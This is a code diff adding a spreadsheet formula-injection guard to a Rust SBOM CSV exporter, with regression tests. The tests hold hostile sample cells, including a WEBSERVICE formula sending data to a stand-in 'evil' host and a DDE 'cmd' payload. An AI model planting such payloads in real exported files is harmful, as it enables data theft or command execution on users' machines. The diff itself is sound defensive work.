@@ -42,10 +42,24 @@ pub fn render_csv(rows: &[SbomRow]) -> String {
 }
 
 fn csv_cell(s: &str) -> String {
-    if s.contains(',') || s.contains('"') || s.contains('\n') {
+    // Formula-injection guard (CWE-1236): spreadsheet applications interpret
+    // a leading = + - @ tab or CR as a formula, and repo-controlled columns
+    // (git author names, manifest paths, package names) are attacker-chosen.
+    // Prefix the final cell with `'` — the standard neutralizer, ignored by
+    // spreadsheet apps — whatever quoting the value needed.
+    let formula = matches!(
+        s.as_bytes().first(),
+        Some(b'=') | Some(b'+') | Some(b'-') | Some(b'@') | Some(b'\t') | Some(b'\r')
+    );
+    let quoted = if s.contains(',') || s.contains('"') || s.contains('\n') {
         format!("\"{}\"", s.replace('"', "\"\""))
     } else {
         s.to_string()
+    };
+    if formula {
+        format!("'{quoted}")
+    } else {
+        quoted
     }
 }
 
@@ -71,5 +85,53 @@ mod tests {
         assert_eq!(lines.len(), 2);
         assert!(lines[1]
             .starts_with("pkg:cargo/serde@1.0.200,serde,rust,1.0.200,direct,1.0,Cargo.toml,"));
+    }
+
+    /// Regression (CWE-1236): repo-controlled values (git author names,
+    /// manifest paths, package names) must never start a cell with a
+    /// spreadsheet formula prefix.
+    #[test]
+    fn csv_cell_neutralizes_formula_prefixes() {
+        for hostile in [
+            "=WEBSERVICE(\"http://evil/\"&A1)",
+            "+cmd|'/C calc'",
+            "-2+3",
+            "@SUM(A1:A9)",
+            "\tformula",
+            "\rformula",
+        ] {
+            let cell = csv_cell(hostile);
+            assert!(
+                cell.starts_with('\''),
+                "hostile cell {hostile:?} must be neutralized, got {cell:?}"
+            );
+        }
+        // Ordinary values pass through untouched.
+        assert_eq!(csv_cell("Ada Lovelace"), "Ada Lovelace");
+        assert_eq!(csv_cell("1.0.200"), "1.0.200");
+        assert_eq!(csv_cell("Cargo.toml"), "Cargo.toml");
+        // Quoting still applies alongside the neutralizer.
+        let cell = csv_cell("=SUM(A1)");
+        assert_eq!(cell, "'=SUM(A1)");
+        let cell = csv_cell("=a,b");
+        assert_eq!(cell, "'\"=a,b\"");
+        // The end-to-end path: a hostile added_by lands neutralized in the CSV.
+        let row = SbomRow {
+            purl: "pkg:npm/left-pad@1.3.0".into(),
+            name: "left-pad".into(),
+            ecosystem: "node".into(),
+            version: "1.3.0".into(),
+            scope: "direct".into(),
+            requirement: "^1.0".into(),
+            manifest: "package.json".into(),
+            added_by: "=WEBSERVICE(\"http://evil/\")".into(),
+            added_date: "2024-01-01T00:00:00Z".into(),
+        };
+        let csv = render_csv(std::slice::from_ref(&row));
+        let hostile_col = csv.lines().nth(1).unwrap().split(',').nth(7).unwrap();
+        assert!(
+            hostile_col.starts_with('\''),
+            "hostile added_by must be neutralized, got {hostile_col:?}"
+        );
     }
 }
